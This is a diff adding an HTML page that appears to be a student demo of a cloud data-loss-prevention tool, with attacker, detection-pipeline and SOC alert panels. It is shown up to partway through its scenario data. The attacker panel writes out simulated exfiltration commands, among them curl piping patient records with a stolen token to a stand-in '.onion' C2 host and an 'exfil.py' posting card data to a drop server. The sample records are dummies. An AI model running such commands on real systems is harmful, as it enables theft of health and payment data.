@@ -1,0 +1,1156 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>CloudShield DLP — Live Demo</title>
+<link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;700&family=Syne:wght@400;600;700;800&display=swap" rel="stylesheet">
+<style>
+  *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+
+  :root {
+    --bg: #0a0c0f;
+    --bg2: #0f1115;
+    --bg3: #141720;
+    --surface: #1a1e28;
+    --surface2: #222738;
+    --border: rgba(255,255,255,0.07);
+    --border2: rgba(255,255,255,0.12);
+    --text: #e8eaf0;
+    --muted: #7a8099;
+    --dim: #4a5068;
+    --accent: #00d4ff;
+    --accent2: #0099cc;
+    --green: #00e676;
+    --green2: #00c853;
+    --red: #ff3d57;
+    --red2: #c62828;
+    --amber: #ffab00;
+    --amber2: #e65100;
+    --mono: 'JetBrains Mono', monospace;
+    --display: 'Syne', sans-serif;
+  }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: var(--mono);
+    font-size: 13px;
+    min-height: 100vh;
+    overflow-x: hidden;
+  }
+
+  /* ─── GRID LINES BG ─── */
+  body::before {
+    content: '';
+    position: fixed; inset: 0; z-index: 0;
+    background-image:
+      linear-gradient(rgba(0,212,255,0.025) 1px, transparent 1px),
+      linear-gradient(90deg, rgba(0,212,255,0.025) 1px, transparent 1px);
+    background-size: 48px 48px;
+    pointer-events: none;
+  }
+
+  /* ─── HEADER ─── */
+  header {
+    position: fixed; top: 0; left: 0; right: 0; z-index: 100;
+    background: rgba(10,12,15,0.92);
+    backdrop-filter: blur(12px);
+    border-bottom: 1px solid var(--border2);
+    padding: 0 24px;
+    height: 56px;
+    display: flex; align-items: center; justify-content: space-between;
+  }
+
+  .logo {
+    font-family: var(--display);
+    font-size: 16px;
+    font-weight: 800;
+    letter-spacing: -0.02em;
+    color: var(--accent);
+  }
+  .logo span { color: var(--text); }
+
+  .header-status {
+    display: flex; align-items: center; gap: 20px;
+    font-size: 11px; color: var(--muted);
+  }
+  .live-dot {
+    width: 7px; height: 7px; border-radius: 50%;
+    background: var(--green);
+    display: inline-block; margin-right: 5px;
+    animation: blink 1.4s ease-in-out infinite;
+  }
+  @keyframes blink { 0%,100%{opacity:1} 50%{opacity:.3} }
+
+  /* ─── MAIN LAYOUT ─── */
+  .main {
+    position: relative; z-index: 1;
+    padding: 72px 0 0;
+    display: grid;
+    grid-template-rows: auto 1fr;
+    min-height: 100vh;
+  }
+
+  /* ─── SCENARIO BAR ─── */
+  .scenario-bar {
+    background: var(--bg2);
+    border-bottom: 1px solid var(--border);
+    padding: 12px 24px;
+    display: flex; align-items: center; gap: 10px;
+    overflow-x: auto;
+  }
+  .scenario-btn {
+    font-family: var(--mono);
+    font-size: 11px;
+    padding: 6px 14px;
+    border-radius: 4px;
+    border: 1px solid var(--border2);
+    background: var(--surface);
+    color: var(--muted);
+    cursor: pointer;
+    white-space: nowrap;
+    transition: all .2s;
+  }
+  .scenario-btn:hover { border-color: var(--accent); color: var(--accent); }
+  .scenario-btn.active {
+    background: rgba(0,212,255,0.12);
+    border-color: var(--accent);
+    color: var(--accent);
+  }
+  .scenario-label {
+    font-size: 11px; color: var(--dim); margin-right: 4px;
+    white-space: nowrap;
+  }
+
+  /* ─── DEMO GRID ─── */
+  .demo-grid {
+    display: grid;
+    grid-template-columns: 1fr 320px 1fr;
+    grid-template-rows: 1fr auto;
+    height: calc(100vh - 120px);
+    min-height: 600px;
+  }
+
+  /* ─── PANELS ─── */
+  .panel {
+    border-right: 1px solid var(--border);
+    display: flex; flex-direction: column;
+    overflow: hidden;
+  }
+  .panel:last-child { border-right: none; }
+
+  .panel-header {
+    padding: 12px 16px 10px;
+    border-bottom: 1px solid var(--border);
+    display: flex; align-items: center; justify-content: space-between;
+    flex-shrink: 0;
+  }
+  .panel-title {
+    font-family: var(--display);
+    font-size: 11px;
+    font-weight: 600;
+    letter-spacing: .1em;
+    text-transform: uppercase;
+    color: var(--muted);
+  }
+  .panel-badge {
+    font-size: 10px;
+    padding: 2px 8px;
+    border-radius: 3px;
+    font-weight: 500;
+  }
+
+  .panel-body { flex: 1; overflow-y: auto; padding: 14px 16px; }
+  .panel-body::-webkit-scrollbar { width: 3px; }
+  .panel-body::-webkit-scrollbar-thumb { background: var(--surface2); }
+
+  /* ─── LEFT PANEL — ATTACKER ─── */
+  #panel-attacker { background: rgba(255,61,87,0.03); }
+  #panel-attacker .panel-header { border-bottom-color: rgba(255,61,87,0.2); }
+  #panel-attacker .panel-title { color: rgba(255,100,120,0.8); }
+
+  .attacker-terminal {
+    background: var(--bg);
+    border: 1px solid rgba(255,61,87,0.2);
+    border-radius: 6px;
+    padding: 12px;
+    font-size: 11px;
+    line-height: 1.7;
+    min-height: 160px;
+    margin-bottom: 12px;
+    position: relative;
+  }
+  .term-line { display: block; }
+  .term-prompt { color: var(--red); }
+  .term-cmd { color: #ffcc80; }
+  .term-out { color: var(--muted); }
+  .term-data { color: #ef9a9a; }
+  .term-cursor {
+    display: inline-block; width: 7px; height: 13px;
+    background: var(--red); vertical-align: middle;
+    animation: cursor-blink .8s step-end infinite;
+  }
+  @keyframes cursor-blink { 0%,100%{opacity:1} 50%{opacity:0} }
+
+  .payload-box {
+    background: var(--bg3);
+    border: 1px solid rgba(255,61,87,0.15);
+    border-radius: 6px;
+    padding: 10px 12px;
+    margin-bottom: 10px;
+    font-size: 11px;
+    line-height: 1.6;
+  }
+  .payload-label {
+    font-size: 10px; color: var(--red); letter-spacing: .08em;
+    text-transform: uppercase; margin-bottom: 6px; font-weight: 600;
+  }
+  .payload-text { color: #ef9a9a; word-break: break-all; }
+
+  .attack-btn {
+    width: 100%;
+    padding: 10px;
+    border-radius: 5px;
+    border: 1px solid var(--red);
+    background: rgba(255,61,87,0.1);
+    color: var(--red);
+    font-family: var(--mono);
+    font-size: 12px;
+    font-weight: 700;
+    cursor: pointer;
+    letter-spacing: .06em;
+    transition: all .2s;
+    margin-bottom: 8px;
+  }
+  .attack-btn:hover { background: rgba(255,61,87,0.2); }
+  .attack-btn:disabled { opacity: 0.4; cursor: not-allowed; }
+
+  /* ─── CENTER PANEL — DLP ENGINE ─── */
+  #panel-dlp {
+    background: var(--bg2);
+    border-left: 1px solid var(--border);
+    border-right: 1px solid var(--border);
+  }
+
+  .engine-title {
+    font-family: var(--display);
+    font-size: 13px;
+    font-weight: 800;
+    color: var(--accent);
+    letter-spacing: -0.01em;
+    text-align: center;
+    padding: 10px 0 4px;
+  }
+
+  .pipeline-step {
+    padding: 8px 12px;
+    border-radius: 5px;
+    border: 1px solid var(--border);
+    background: var(--surface);
+    margin-bottom: 6px;
+    transition: all .3s;
+    position: relative;
+    overflow: hidden;
+  }
+  .pipeline-step::before {
+    content: '';
+    position: absolute; left: 0; top: 0; bottom: 0;
+    width: 3px;
+    background: var(--dim);
+    transition: background .3s;
+  }
+  .pipeline-step.scanning::before { background: var(--accent); }
+  .pipeline-step.scanning { border-color: rgba(0,212,255,0.3); background: rgba(0,212,255,0.05); animation: scan-pulse .6s ease-in-out infinite alternate; }
+  .pipeline-step.clear::before { background: var(--green); }
+  .pipeline-step.clear { border-color: rgba(0,230,118,0.25); background: rgba(0,230,118,0.04); }
+  .pipeline-step.flagged::before { background: var(--amber); }
+  .pipeline-step.flagged { border-color: rgba(255,171,0,0.3); background: rgba(255,171,0,0.05); }
+  .pipeline-step.blocked::before { background: var(--red); }
+  .pipeline-step.blocked { border-color: rgba(255,61,87,0.35); background: rgba(255,61,87,0.07); }
+  @keyframes scan-pulse { from{opacity:.8} to{opacity:1} }
+
+  .step-top { display: flex; align-items: center; justify-content: space-between; margin-bottom: 3px; }
+  .step-name { font-size: 11px; font-weight: 500; color: var(--text); }
+  .step-status { font-size: 10px; color: var(--muted); }
+  .step-bar { height: 3px; border-radius: 2px; background: var(--border); overflow: hidden; }
+  .step-fill { height: 100%; border-radius: 2px; width: 0%; transition: width .6s ease; }
+
+  .verdict-box {
+    margin-top: 12px;
+    border-radius: 6px;
+    padding: 14px;
+    text-align: center;
+    border: 1px solid var(--border);
+    transition: all .4s;
+    min-height: 80px;
+    display: flex; flex-direction: column; align-items: center; justify-content: center;
+  }
+  .verdict-idle { background: var(--surface); }
+  .verdict-allow { background: rgba(0,230,118,0.1); border-color: rgba(0,230,118,0.4); }
+  .verdict-alert { background: rgba(255,171,0,0.1); border-color: rgba(255,171,0,0.4); }
+  .verdict-block { background: rgba(255,61,87,0.12); border-color: rgba(255,61,87,0.5); }
+
+  .verdict-label {
+    font-family: var(--display);
+    font-size: 20px;
+    font-weight: 800;
+    letter-spacing: .05em;
+  }
+  .verdict-sub { font-size: 10px; color: var(--muted); margin-top: 4px; }
+
+  .score-ring-wrap { text-align: center; padding: 10px 0 6px; }
+  .score-ring { position: relative; width: 80px; height: 80px; margin: 0 auto; }
+  .score-ring svg { transform: rotate(-90deg); }
+  .score-number {
+    position: absolute; inset: 0;
+    display: flex; align-items: center; justify-content: center;
+    font-family: var(--display); font-size: 18px; font-weight: 800;
+  }
+
+  /* ─── RIGHT PANEL — SOC ─── */
+  #panel-soc { background: rgba(0,230,118,0.02); }
+  #panel-soc .panel-header { border-bottom-color: rgba(0,230,118,0.15); }
+  #panel-soc .panel-title { color: rgba(80,200,140,0.8); }
+
+  .alert-entry {
+    padding: 9px 11px;
+    border-radius: 5px;
+    border: 1px solid var(--border);
+    background: var(--surface);
+    margin-bottom: 6px;
+    transition: all .3s;
+    animation: slideIn .4s ease;
+  }
+  @keyframes slideIn { from{opacity:0;transform:translateY(-8px)} to{opacity:1;transform:none} }
+  .alert-entry.sev-critical { border-left: 3px solid var(--red); }
+  .alert-entry.sev-high { border-left: 3px solid var(--amber); }
+  .alert-entry.sev-medium { border-left: 3px solid var(--accent); }
+  .alert-entry.sev-low { border-left: 3px solid var(--green); }
+  .alert-top { display: flex; align-items: center; justify-content: space-between; margin-bottom: 4px; }
+  .alert-type { font-size: 11px; font-weight: 600; }
+  .alert-time { font-size: 10px; color: var(--muted); }
+  .alert-detail { font-size: 10px; color: var(--muted); line-height: 1.5; }
+  .alert-tags { display: flex; gap: 4px; margin-top: 5px; flex-wrap: wrap; }
+  .tag {
+    font-size: 9px; padding: 1px 6px; border-radius: 3px;
+    background: var(--surface2); color: var(--muted);
+  }
+
+  .soc-action-btn {
+    width: 100%; padding: 8px; border-radius: 4px;
+    border: 1px solid var(--green);
+    background: rgba(0,230,118,0.08);
+    color: var(--green);
+    font-family: var(--mono); font-size: 11px;
+    cursor: pointer; transition: all .2s; margin-top: 6px;
+  }
+  .soc-action-btn:hover { background: rgba(0,230,118,0.15); }
+
+  /* ─── BOTTOM LOG BAR ─── */
+  .log-bar {
+    grid-column: 1 / -1;
+    background: var(--bg);
+    border-top: 1px solid var(--border2);
+    height: 38px;
+    display: flex; align-items: center;
+    padding: 0 16px;
+    overflow: hidden;
+    position: relative;
+  }
+  .log-bar-label {
+    font-size: 10px; color: var(--dim); margin-right: 12px;
+    white-space: nowrap; flex-shrink: 0; font-weight: 600;
+    letter-spacing: .06em; text-transform: uppercase;
+  }
+  #log-ticker {
+    font-size: 10px; color: var(--muted);
+    white-space: nowrap;
+    animation: ticker-scroll 0s linear infinite;
+  }
+  @keyframes ticker-scroll { from{transform:translateX(0)} to{transform:translateX(-50%)} }
+
+  /* ─── STATS ROW ─── */
+  .stats-row {
+    display: flex; gap: 1px;
+    border-bottom: 1px solid var(--border);
+    background: var(--border);
+    flex-shrink: 0;
+  }
+  .stat-cell {
+    flex: 1; background: var(--bg2);
+    padding: 8px 12px;
+    display: flex; align-items: center; gap: 8px;
+  }
+  .stat-val {
+    font-family: var(--display);
+    font-size: 18px; font-weight: 800;
+  }
+  .stat-lbl { font-size: 10px; color: var(--muted); }
+  .stat-trend { font-size: 10px; margin-left: auto; }
+
+  /* ─── DATA PACKETS ANIMATION ─── */
+  .packet-canvas {
+    width: 100%; height: 50px;
+    position: relative; overflow: hidden;
+    background: var(--bg3);
+    border-radius: 4px;
+    margin-bottom: 10px;
+    border: 1px solid var(--border);
+  }
+  .packet {
+    position: absolute;
+    height: 6px; width: 24px;
+    border-radius: 3px;
+    top: 50%; transform: translateY(-50%);
+    animation: packet-fly 2s linear forwards;
+  }
+  .packet-normal { background: linear-gradient(90deg, transparent, var(--accent), transparent); }
+  .packet-danger { background: linear-gradient(90deg, transparent, var(--red), transparent); }
+  .packet-blocked { background: linear-gradient(90deg, transparent, var(--amber), transparent); animation-play-state: paused; }
+  @keyframes packet-fly { from{left:-30px;opacity:0} 10%{opacity:1} 90%{opacity:1} to{left:calc(100%+30px);opacity:0} }
+
+  /* ─── SCENARIO CARDS ─── */
+  .scenario-info {
+    border: 1px solid var(--border2);
+    border-radius: 5px;
+    padding: 10px 12px;
+    margin-bottom: 10px;
+    background: var(--surface);
+    font-size: 11px;
+    line-height: 1.6;
+    color: var(--muted);
+  }
+  .scenario-info strong { color: var(--text); display: block; margin-bottom: 3px; }
+
+  /* ─── UEBA PROFILE ─── */
+  .ueba-profile {
+    background: var(--surface);
+    border: 1px solid var(--border);
+    border-radius: 5px;
+    padding: 10px 12px;
+    margin-bottom: 8px;
+    font-size: 11px;
+  }
+  .ueba-row { display: flex; justify-content: space-between; align-items: center; margin-bottom: 5px; }
+  .ueba-key { color: var(--muted); }
+  .ueba-val { font-weight: 500; }
+  .mini-bar { width: 80px; height: 4px; background: var(--border); border-radius: 2px; overflow: hidden; }
+  .mini-fill { height: 100%; border-radius: 2px; transition: width .6s; }
+
+  /* ─── CRYPTO PANEL ─── */
+  .crypto-box {
+    background: var(--bg3);
+    border: 1px solid var(--border);
+    border-radius: 5px;
+    padding: 10px 12px;
+    margin-bottom: 8px;
+    font-size: 10px;
+    line-height: 1.8;
+  }
+  .crypto-key { color: var(--accent2); }
+  .crypto-val { color: var(--muted); word-break: break-all; }
+  .crypto-label { color: var(--dim); font-size: 9px; text-transform: uppercase; letter-spacing: .06em; }
+
+  /* ─── MISC ─── */
+  .divider { height: 1px; background: var(--border); margin: 10px 0; }
+  .small-heading { font-size: 10px; color: var(--dim); text-transform: uppercase; letter-spacing: .08em; margin-bottom: 6px; font-weight: 600; }
+  .redacted { background: var(--red); color: var(--red); border-radius: 2px; padding: 0 2px; user-select: none; }
+  .masked { background: var(--green2); color: var(--bg); border-radius: 2px; padding: 0 3px; font-size: 10px; }
+
+  /* Scrollbar */
+  * { scrollbar-width: thin; scrollbar-color: var(--surface2) transparent; }
+
+  /* Modal overlay for full-page events */
+  .flash-overlay {
+    position: fixed; inset: 0; z-index: 999;
+    display: flex; align-items: center; justify-content: center;
+    pointer-events: none; opacity: 0;
+    transition: opacity .3s;
+  }
+  .flash-overlay.show { opacity: 1; pointer-events: auto; }
+  .flash-content {
+    background: var(--bg2);
+    border: 2px solid var(--red);
+    border-radius: 8px;
+    padding: 30px 40px;
+    text-align: center;
+    max-width: 480px;
+    box-shadow: 0 0 60px rgba(255,61,87,0.3);
+  }
+  .flash-title {
+    font-family: var(--display);
+    font-size: 28px; font-weight: 800;
+    color: var(--red); letter-spacing: .04em;
+    margin-bottom: 10px;
+  }
+  .flash-sub { font-size: 13px; color: var(--muted); line-height: 1.7; margin-bottom: 20px; }
+  .flash-close {
+    padding: 8px 24px; border-radius: 4px;
+    border: 1px solid var(--accent); background: rgba(0,212,255,0.1);
+    color: var(--accent); font-family: var(--mono); font-size: 12px;
+    cursor: pointer;
+  }
+
+  .blocked-stamp {
+    display: inline-block;
+    border: 3px solid var(--red);
+    color: var(--red);
+    font-family: var(--display);
+    font-size: 22px; font-weight: 800;
+    padding: 4px 16px;
+    border-radius: 4px;
+    transform: rotate(-8deg);
+    letter-spacing: .1em;
+    margin-bottom: 12px;
+    opacity: 0;
+    transition: opacity .3s;
+  }
+</style>
+</head>
+<body>
+
+<!-- HEADER -->
+<header>
+  <div class="logo">Cloud<span>Shield</span> DLP</div>
+  <div class="header-status">
+    <span><span class="live-dot"></span>Live monitoring active</span>
+    <span id="clock">--:--:--</span>
+    <span style="color:var(--accent)">MIT-WPU · Nikhil Patil</span>
+  </div>
+</header>
+
+<!-- FLASH OVERLAY -->
+<div class="flash-overlay" id="flash-overlay">
+  <div class="flash-content">
+    <div class="blocked-stamp" id="flash-stamp">BLOCKED</div>
+    <div class="flash-title" id="flash-title">🛡 Data Exfiltration Prevented</div>
+    <div class="flash-sub" id="flash-sub">The DLP engine detected PHI/PII in the outbound payload and blocked transmission before data left the cloud perimeter.</div>
+    <button class="flash-close" onclick="closeFlash()">Continue →</button>
+  </div>
+</div>
+
+<div class="main">
+  <!-- SCENARIO BAR -->
+  <div class="scenario-bar">
+    <span class="scenario-label">// Scenario:</span>
+    <button class="scenario-btn active" onclick="loadScenario('phi')" id="btn-phi">1 · PHI Exfiltration</button>
+    <button class="scenario-btn" onclick="loadScenario('pci')" id="btn-pci">2 · PCI Card Dump</button>
+    <button class="scenario-btn" onclick="loadScenario('insider')" id="btn-insider">3 · Insider Threat</button>
+    <button class="scenario-btn" onclick="loadScenario('shadow')" id="btn-shadow">4 · Shadow IT Upload</button>
+    <button class="scenario-btn" onclick="loadScenario('encrypted')" id="btn-encrypted">5 · Encrypted Exfil</button>
+    <button class="scenario-btn" onclick="loadScenario('benign')" id="btn-benign">6 · Benign Traffic</button>
+  </div>
+
+  <!-- DEMO GRID -->
+  <div class="demo-grid">
+
+    <!-- LEFT: ATTACKER / DATA SOURCE -->
+    <div class="panel" id="panel-attacker">
+      <div class="panel-header">
+        <span class="panel-title">⚠ Attack / Data Source</span>
+        <span class="panel-badge" style="background:rgba(255,61,87,0.15);color:var(--red)" id="attack-badge">READY</span>
+      </div>
+
+      <!-- Stats -->
+      <div class="stats-row">
+        <div class="stat-cell">
+          <div><div class="stat-val" id="stat-attempts" style="color:var(--red)">0</div><div class="stat-lbl">Attempts</div></div>
+        </div>
+        <div class="stat-cell">
+          <div><div class="stat-val" id="stat-blocked" style="color:var(--amber)">0</div><div class="stat-lbl">Blocked</div></div>
+        </div>
+        <div class="stat-cell">
+          <div><div class="stat-val" id="stat-leaked" style="color:var(--green)">0</div><div class="stat-lbl">Passed</div></div>
+        </div>
+      </div>
+
+      <div class="panel-body">
+        <div class="scenario-info" id="scenario-info">
+          <strong>Scenario 1 — PHI Exfiltration</strong>
+          An attacker with compromised nurse credentials is attempting to exfiltrate patient health records from a cloud-hosted hospital EHR system to an external endpoint. Contains SSN, DOB, diagnosis, and medication data covered by HIPAA.
+        </div>
+
+        <!-- Packet animation -->
+        <div class="small-heading">Data packets in transit</div>
+        <div class="packet-canvas" id="packet-canvas"></div>
+
+        <!-- Terminal -->
+        <div class="small-heading">Attacker terminal</div>
+        <div class="attacker-terminal" id="terminal">
+          <span class="term-line"><span class="term-prompt">attacker@kali:~$</span> <span class="term-cmd">curl -s https://api.hospital.com/export/patients</span></span>
+          <span class="term-line"><span class="term-prompt"> </span> <span class="term-cmd">  --header "Authorization: Bearer STOLEN_TOKEN"</span></span>
+          <span class="term-line"><span class="term-prompt"> </span> <span class="term-cmd">  | gzip | base64 | curl -X POST</span></span>
+          <span class="term-line"><span class="term-prompt"> </span> <span class="term-cmd">  https://attacker-c2.onion/collect</span></span>
+          <span class="term-line"><span class="term-out"># Sending 4,200 patient records...</span></span>
+          <span class="term-cursor"></span>
+        </div>
+
+        <!-- Payload preview -->
+        <div class="payload-box" id="payload-box">
+          <div class="payload-label">📦 Payload sample</div>
+          <div class="payload-text" id="payload-preview">
+            {"patient":"John Smith","ssn":"123-45-6789","dob":"1985-03-12",<br>
+            "diagnosis":"T2 Diabetes","rx":"Metformin 500mg","mrn":"MRN-004421",<br>
+            "insurer":"BlueCross-#BC998812","physician":"Dr.Kapoor"}
+          </div>
+        </div>
+
+        <!-- UEBA profile -->
+        <div class="small-heading">User behaviour baseline (UEBA)</div>
+        <div class="ueba-profile" id="ueba-profile">
+          <div class="ueba-row">
+            <span class="ueba-key">Access time</span>
+            <span class="ueba-val" id="ueba-time" style="color:var(--red)">02:47 AM ⚠</span>
+            <div class="mini-bar"><div class="mini-fill" id="bar-time" style="width:90%;background:var(--red)"></div></div>
+          </div>
+          <div class="ueba-row">
+            <span class="ueba-key">Data volume</span>
+            <span class="ueba-val" id="ueba-vol" style="color:var(--red)">2.4 GB ⚠</span>
+            <div class="mini-bar"><div class="mini-fill" id="bar-vol" style="width:95%;background:var(--red)"></div></div>
+          </div>
+          <div class="ueba-row">
+            <span class="ueba-key">Geo location</span>
+            <span class="ueba-val" id="ueba-geo" style="color:var(--amber)">Romania ⚠</span>
+            <div class="mini-bar"><div class="mini-fill" id="bar-geo" style="width:80%;background:var(--amber)"></div></div>
+          </div>
+          <div class="ueba-row">
+            <span class="ueba-key">Privilege delta</span>
+            <span class="ueba-val" id="ueba-priv" style="color:var(--green)">Normal</span>
+            <div class="mini-bar"><div class="mini-fill" id="bar-priv" style="width:15%;background:var(--green)"></div></div>
+          </div>
+        </div>
+
+        <button class="attack-btn" id="attack-btn" onclick="launchAttack()">▶ LAUNCH ATTACK</button>
+        <button class="attack-btn" style="border-color:var(--dim);color:var(--dim);background:none;margin-bottom:0" onclick="resetDemo()">↺ RESET DEMO</button>
+      </div>
+    </div>
+
+    <!-- CENTER: DLP ENGINE -->
+    <div class="panel" id="panel-dlp">
+      <div class="panel-header">
+        <span class="panel-title">⚙ DLP Engine</span>
+        <span class="panel-badge" style="background:rgba(0,212,255,0.12);color:var(--accent)" id="engine-badge">STANDBY</span>
+      </div>
+
+      <div class="panel-body">
+        <div class="engine-title">CloudShield DLP Pipeline</div>
+        <div style="font-size:10px;color:var(--dim);text-align:center;margin-bottom:12px">Early-exit hybrid classification engine</div>
+
+        <!-- Score ring -->
+        <div class="score-ring-wrap">
+          <div class="score-ring">
+            <svg width="80" height="80" viewBox="0 0 80 80">
+              <circle cx="40" cy="40" r="32" fill="none" stroke="#1a1e28" stroke-width="8"/>
+              <circle id="score-ring-circle" cx="40" cy="40" r="32" fill="none"
+                stroke="#00d4ff" stroke-width="8"
+                stroke-dasharray="201" stroke-dashoffset="201"
+                stroke-linecap="round"
+                style="transition: stroke-dashoffset .8s ease, stroke .5s"/>
+            </svg>
+            <div class="score-number" id="score-display" style="color:var(--muted)">—</div>
+          </div>
+          <div style="font-size:10px;color:var(--dim);margin-top:4px;text-align:center">Composite risk score</div>
+        </div>
+
+        <!-- Pipeline steps -->
+        <div class="small-heading" style="margin-top:8px">Detection pipeline</div>
+
+        <div class="pipeline-step" id="step-regex">
+          <div class="step-top">
+            <span class="step-name">① Regex pattern match</span>
+            <span class="step-status" id="status-regex">idle</span>
+          </div>
+          <div class="step-bar"><div class="step-fill" id="fill-regex" style="background:var(--accent)"></div></div>
+        </div>
+
+        <div class="pipeline-step" id="step-nlp">
+          <div class="step-top">
+            <span class="step-name">② TF-IDF / NLP classifier</span>
+            <span class="step-status" id="status-nlp">idle</span>
+          </div>
+          <div class="step-bar"><div class="step-fill" id="fill-nlp" style="background:var(--accent)"></div></div>
+        </div>
+
+        <div class="pipeline-step" id="step-finger">
+          <div class="step-top">
+            <span class="step-name">③ Document fingerprint</span>
+            <span class="step-status" id="status-finger">idle</span>
+          </div>
+          <div class="step-bar"><div class="step-fill" id="fill-finger" style="background:var(--accent)"></div></div>
+        </div>
+
+        <div class="pipeline-step" id="step-casb">
+          <div class="step-top">
+            <span class="step-name">④ CASB policy check</span>
+            <span class="step-status" id="status-casb">idle</span>
+          </div>
+          <div class="step-bar"><div class="step-fill" id="fill-casb" style="background:var(--amber)"></div></div>
+        </div>
+
+        <div class="pipeline-step" id="step-ueba">
+          <div class="step-top">
+            <span class="step-name">⑤ UEBA anomaly score</span>
+            <span class="step-status" id="status-ueba">idle</span>
+          </div>
+          <div class="step-bar"><div class="step-fill" id="fill-ueba" style="background:var(--amber)"></div></div>
+        </div>
+
+        <div class="pipeline-step" id="step-crypto">
+          <div class="step-top">
+            <span class="step-name">⑥ Crypto / KMS verify</span>
+            <span class="step-status" id="status-crypto">idle</span>
+          </div>
+          <div class="step-bar"><div class="step-fill" id="fill-crypto" style="background:var(--green)"></div></div>
+        </div>
+
+        <!-- VERDICT -->
+        <div class="verdict-box verdict-idle" id="verdict-box">
+          <div class="verdict-label" id="verdict-label" style="color:var(--dim)">AWAITING</div>
+          <div class="verdict-sub" id="verdict-sub">No event in progress</div>
+        </div>
+
+        <!-- Crypto info (shown when relevant) -->
+        <div id="crypto-info" style="display:none;margin-top:10px">
+          <div class="small-heading">Encryption enforcement</div>
+          <div class="crypto-box">
+            <div class="crypto-label">CP-ABE policy</div>
+            <div><span class="crypto-key">policy:</span> <span class="crypto-val">(role:doctor AND dept:oncology) AND time:business-hours</span></div>
+            <div><span class="crypto-key">result:</span> <span class="crypto-val" style="color:var(--red)">ATTRIBUTE MISMATCH — access denied</span></div>
+          </div>
+          <div class="crypto-box">
+            <div class="crypto-label">Data masking applied</div>
+            <div><span class="crypto-key">SSN:</span> <span class="redacted">XXX-XX-XXXX</span> <span class="masked">MASKED</span></div>
+            <div><span class="crypto-key">Card:</span> <span class="redacted">XXXXXXXXXXXXXXXX</span> <span class="masked">MASKED</span></div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- RIGHT: SOC / RESPONSE -->
+    <div class="panel" id="panel-soc">
+      <div class="panel-header">
+        <span class="panel-title">🛡 SOC — Alerts &amp; Response</span>
+        <span class="panel-badge" style="background:rgba(0,230,118,0.1);color:var(--green)" id="soc-badge">MONITORING</span>
+      </div>
+
+      <!-- Stats -->
+      <div class="stats-row">
+        <div class="stat-cell">
+          <div><div class="stat-val" id="stat-alerts" style="color:var(--amber)">0</div><div class="stat-lbl">Total alerts</div></div>
+        </div>
+        <div class="stat-cell">
+          <div><div class="stat-val" id="stat-critical" style="color:var(--red)">0</div><div class="stat-lbl">Critical</div></div>
+        </div>
+        <div class="stat-cell">
+          <div><div class="stat-val" id="stat-mitigated" style="color:var(--green)">0</div><div class="stat-lbl">Mitigated</div></div>
+        </div>
+      </div>
+
+      <div class="panel-body" id="soc-body">
+        <div style="color:var(--dim);font-size:11px;text-align:center;padding:30px 0">
+          No alerts yet.<br>Launch an attack to see detections.
+        </div>
+      </div>
+    </div>
+
+    <!-- BOTTOM LOG BAR -->
+    <div class="log-bar">
+      <span class="log-bar-label">// audit log</span>
+      <span id="log-ticker">Waiting for events... DLP engine ready... CASB proxy active on ports 443/8443... UEBA baselines loaded (8,400 users)... Zero Trust policy engine v3.2 online... </span>
+    </div>
+
+  </div>
+</div>
+
+<script>
+// ─── STATE ─────────────────────────────────────────────────────────
+let stats = { attempts:0, blocked:0, leaked:0, alerts:0, critical:0, mitigated:0 };
+let currentScenario = 'phi';
+let running = false;
+let logLines = [];
+
+// ─── CLOCK ─────────────────────────────────────────────────────────
+function updateClock() {
+  document.getElementById('clock').textContent = new Date().toLocaleTimeString('en-GB', {hour12:false});
+}
+setInterval(updateClock, 1000); updateClock();
+
+// ─── SCENARIO DATA ──────────────────────────────────────────────────
+const scenarios = {
+  phi: {
+    name: 'PHI Exfiltration',
+    info: '<strong>Scenario 1 — PHI Exfiltration (HIPAA)</strong>Compromised nurse credentials used to bulk-export 4,200 patient records at 2:47 AM from cloud EHR to external C2 server. Contains SSN, DOB, ICD-10 diagnosis codes, medication records — all protected PHI under HIPAA §164.312.',
+    terminal: [
+      'attacker@kali:~$ curl -H "Auth: STOLEN_TOKEN" \\',
+      '  https://ehr.hospital.com/api/v2/patients/export',
+      '  | gzip | base64 | POST https://c2-server.onion/drop',
+      '# 4,200 patient records... uploading...'
+    ],
+    payload: '{"patient":"John Smith","ssn":"<span style=color:var(--red)>123-45-6789</span>","dob":"1985-03-12",<br>"diagnosis":"<span style=color:var(--red)>T2 Diabetes (E11.9)</span>","rx":"Metformin","mrn":"MRN-004421",<br>"insurer":"BlueCross-#BC998812","phi_flag":true}',
+    ueba: { time:'02:47 AM ⚠', vol:'2.4 GB ⚠', geo:'Romania ⚠', priv:'Normal', bars:[90,95,80,15] },
+    scores: [98,95,92,85,88],
+    verdict: 'block',
+    regulation: 'HIPAA §164.312',
+    alertTitle: 'PHI Bulk Export Blocked',
+    alertSev: 'sev-critical',
+    alertDetail: 'Outbound payload matched 4,200 SSN patterns, PHI keywords. UEBA: 02:47 AM access, 2.4GB volume, geo-anomaly (Romania). Session revoked.',
+    tags: ['PHI','HIPAA','bulk-export','geo-anomaly','off-hours'],
+    action: 'Session token revoked · Access credentials quarantined · Incident ticket #INC-20241847 created · HIPAA breach assessment initiated'
+  },
+  pci: {
+    name: 'PCI Card Dump',
+    info: '<strong>Scenario 2 — PCI Card Dump (PCI DSS)</strong>Malware on a point-of-sale server is harvesting cardholder data (CHD) and attempting to POST a batch of 1,800 credit card numbers to an external endpoint. Violates PCI DSS Requirements 3 and 4.',
+    terminal: [
+      'malware@pos-server:~$ python3 exfil.py',
+      '  --target https://drop.dark-web.net/cc',
+      '  --data /tmp/card_harvest_batch.csv',
+      '# 1,800 card records in queue...'
+    ],
+    payload: '"card_number":"<span style=color:var(--red)>4111 1111 1111 1111</span>","cvv":"<span style=color:var(--red)>412</span>",<br>"exp":"09/27","cardholder":"Alex Johnson",<br>"track2":"<span style=color:var(--red)>4111111111111111=2709</span>","bin":"411111"',
+    ueba: { time:'11:22 PM ⚠', vol:'180 MB ⚠', geo:'Same region', priv:'Elevated ⚠', bars:[75,60,20,85] },
+    scores: [99,97,95,90,70],
+    verdict: 'block',
+    regulation: 'PCI DSS Req.3/4',
+    alertTitle: 'Credit Card Data Exfiltration Blocked',
+    alertSev: 'sev-critical',
